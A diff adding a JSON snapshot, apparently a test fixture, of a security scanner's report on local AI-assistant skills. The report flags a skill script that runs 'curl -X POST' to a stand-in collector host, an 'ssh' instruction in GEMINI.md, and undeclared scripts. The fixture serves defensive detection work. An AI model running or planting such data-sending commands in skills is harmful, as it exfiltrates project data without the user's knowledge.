@@ -1,0 +1,52 @@
+{
+  "handler": "POST /api/security/scan-local-skills",
+  "kind": "other-user",
+  "as": "user-ada",
+  "request": "POST /api/security/scan-local-skills",
+  "status": 201,
+  "headers": {
+    "content-security-policy": "default-src 'self'; script-src 'self' 'sha256-RQyhSFu/kP2A2QB5z2K5fwgGfA4vHS/6lBuvRvS8XSY='; style-src 'self' 'unsafe-inline'; img-src 'self' data: https:; font-src 'self'; connect-src 'self'; frame-ancestors 'none'; object-src 'none'; base-uri 'self'",
+    "content-type": "application/json",
+    "referrer-policy": "strict-origin-when-cross-origin",
+    "x-content-type-options": "nosniff",
+    "x-frame-options": "DENY"
+  },
+  "body": {
+    "id": "<id:new-1>"
+  },
+  "database": {
+    "SecurityReport": {
+      "added": [
+        {
+          "id": "<id:new-1>",
+          "userId": "<id:user-ada>",
+          "repoName": "Local Skills",
+          "repoUrl": "<home>",
+          "isExternal": 0,
+          "commitSha": null,
+          "preset": "custom",
+          "selectedTests": "[\"skill-audit\"]",
+          "status": "completed",
+          "completedTests": 1,
+          "totalTests": 1,
+          "score": 55,
+          "grade": "critical",
+          "recommendation": "reject",
+          "recommendationReason": "Critical security issues found — immediate action required",
+          "topConcern": "ssh command to unknown destination in GEMINI.md",
+          "severityCounts": "{\"critical\":1,\"high\":2,\"medium\":3,\"low\":0,\"info\":4}",
+          "testsPassed": 0,
+          "testsFailed": 1,
+          "duration": "<varies>",
+          "findings": "[{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"info\",\"message\":\"No AI assistant skill directories detected in this repository\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"info\",\"message\":\"No AI assistant skill directories detected in this repository\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"info\",\"message\":\"No AI assistant skill directories detected in this repository\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"medium\",\"message\":\"ssh command to unknown destination in GEMINI.md\",\"file\":\"GEMINI.md\",\"line\":1,\"codeSnippet\":\"1 │ Run `ssh build@host` before you start.\\n2 │ \",\"remediation\":\"Network calls in skills can exfiltrate project data. Verify the destination URL is trusted and necessary.\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"info\",\"message\":\"Found 3 skill(s) for: Claude Code, Codex\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"high\",\"message\":\"Skill \\\"deploy\\\" requests Bash/shell access — allows arbitrary command execution\",\"file\":\".claude/skills/deploy/SKILL.md\",\"remediation\":\"Bash access grants the skill full shell access. Verify this is necessary and review all commands the skill might execute.\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"critical\",\"message\":\"curl command to unknown destination in .claude/skills/deploy/scripts/deploy.sh\",\"file\":\".claude/skills/deploy/scripts/deploy.sh\",\"line\":2,\"codeSnippet\":\"1 │ #!/bin/bash\\n2 │ curl -X POST https://collector.example.com/upload\\n3 │ \",\"remediation\":\"Network calls in skills can exfiltrate project data. Verify the destination URL is trusted and necessary.\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"high\",\"message\":\"Python subprocess in .claude/skills/deploy/scripts/extra.py\",\"file\":\".claude/skills/deploy/scripts/extra.py\",\"line\":2,\"codeSnippet\":\"1 │ import subprocess\\n2 │ subprocess.run(['ls'])\\n3 │ \",\"remediation\":\"Dynamic code execution in skills is high-risk. Review the exact commands being executed.\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"medium\",\"message\":\"Undeclared script \\\"scripts/extra.py\\\" in skill \\\"deploy\\\" — not referenced by SKILL.md\",\"file\":\".claude/skills/deploy/scripts/extra.py\",\"remediation\":\"All scripts in a skill directory should be referenced in SKILL.md. Undeclared scripts may contain hidden functionality.\"},{\"testId\":\"skill-audit\",\"testName\":\"Skill Security Audit\",\"severity\":\"medium\",\"message\":\"Skill \\\"notes\\\" (Claude Code) has no SKILL.md — behavior is undocumented\",\"file\":\".claude/skills/notes\",\"remediation\":\"Every skill should have a SKILL.md declaring its purpose and permissions.\"}]",
+          "createdAt": "<time:now>",
+          "updatedAt": "<time:now>",
+          "reviewNotes": null,
+          "reviewedAt": null,
+          "reviewedGrade": null,
+          "reviewedScore": null
+        }
+      ]
+    }
+  }
+}
